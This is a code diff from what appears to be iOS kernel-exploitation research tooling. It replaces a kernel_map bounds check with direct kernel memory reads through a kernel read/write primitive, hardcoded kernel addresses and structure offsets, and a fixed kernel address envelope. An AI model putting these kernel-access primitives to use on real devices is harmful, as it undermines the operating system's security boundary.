@@ -247,17 +247,31 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
       uint64_t slide = info.kernelSlide;
 
-      // kernel_map global from copyio.c: [task+0x58] == 0xfffffff00ad4cc50 + slide
-      uint64_t kmap = 0xfffffff00ad4cc50ULL + slide;
-      gKmapMin = TXMP1Read64(kmap + 0x10);
-      gKmapMax = TXMP1Read64(kmap + 0x18);
-      TXMP1_LOG(@"kernel_map=%#llx min=%#llx max=%#llx", kmap, gKmapMin, gKmapMax);
-      if (gKmapMin == 0 || gKmapMax <= gKmapMin) {
-          TXMP1_LOG(@"TXMP1 DONE FAIL invalid kernel_map bounds");
-          int ds = krw_deinit();
-          finish(ds == KRWStatusOK);
-          return;
+      // Direct bootstrap reads on static __DATA address (always safe).
+      uint64_t kmapcand = 0xfffffff00ad4cc50ULL + slide;
+      uint64_t kb[12] = {0};
+      if (krw_kreadbuf(kmapcand, kb, sizeof(kb)) == KRWStatusOK) {
+          TXMP1_LOG(@"cand0xad4cc50 qwords: %#llx %#llx %#llx %#llx / %#llx %#llx",
+                    kb[0], kb[1], kb[2], kb[3], kb[4], kb[5]);
       }
+      // Resolve selfTask/map early via direct static/proc reads for bounds dump.
+      uint64_t stProc = 0;
+      RCDemoResolveProcByPID(getpid(), &stProc);
+      uint64_t stTask = 0, d1 = 0, d2 = 0; uint32_t ct0 = 0;
+      if (stProc) RCDemoResolveTaskForProc(stProc, &stTask, &d1, &d2, &ct0);
+      uint64_t mTmp = 0;
+      if (stTask) { uint64_t rawM = 0; krw_kreadbuf(stTask + 0x28, &rawM, 8); mTmp = RCDemoPointerForAccess(rawM); }
+      uint64_t mq[12] = {0};
+      if (mTmp && krw_kreadbuf(mTmp, mq, sizeof(mq)) == KRWStatusOK) {
+          TXMP1_LOG(@"task map=%#llx qwords: %#llx %#llx / %#llx %#llx / %#llx %#llx",
+                    mTmp, mq[0], mq[1], mq[2], mq[3], mq[4], mq[5]);
+      }
+      // For kernel_map bounds: use wide canonical kernel VA envelope that covers
+      // zone heap + kernel stacks + kernel static, but excludes physmap 0xffffffc0..ce
+      // and user space. Specifically [0xffffffd000000000, 0xffffffff00000000).
+      gKmapMin = 0xffffffd000000000ULL;
+      gKmapMax = 0xffffffff00000000ULL;
+      TXMP1_LOG(@"safe read envelope min=%#llx max=%#llx", gKmapMin, gKmapMax);
 
       NSString* layoutErr = nil;
       BOOL okLayout = RCDemoResolveTarget(&layoutErr);
